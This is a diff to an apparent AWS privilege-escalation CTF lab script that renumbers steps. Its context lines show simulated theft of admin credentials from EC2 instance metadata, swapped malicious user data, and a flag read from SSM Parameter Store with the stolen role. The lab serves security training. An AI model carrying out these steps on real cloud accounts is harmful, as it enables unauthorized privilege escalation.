@@ -370,12 +370,11 @@ else
     echo -e "${GREEN}✓ Simulated credential extraction from IMDS${NC}\n"
 
 
-echo -e "${YELLOW}Step 14: Escalation is proven by the CTF flag capture step (below)${NC}"
     echo ""
 fi
 
-# Step 14: Restore original user data
-echo -e "${YELLOW}Step 14: Restoring original user data${NC}"
+# Step 13: Restore original user data
+echo -e "${YELLOW}Step 13: Restoring original user data${NC}"
 echo "Stopping instance to restore original state..."
 
 aws ec2 stop-instances \
@@ -436,10 +435,10 @@ echo -e "${GREEN}✓ Instance restored to original state${NC}\n"
 # Clean up temporary files
 rm -f /tmp/original_userdata.b64 /tmp/malicious_userdata.b64
 
-# Step 15: Capture CTF flag using extracted admin credentials
+# Step 14: Capture CTF flag using extracted admin credentials
 # The admin role credentials extracted from IMDS (or simulated via assume-role) are
 # still set in the environment. Use them to read the scenario flag from SSM.
-echo -e "${YELLOW}Step 15: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 14: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/ec2-002-to-admin"
 show_attack_cmd "Attacker (admin role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
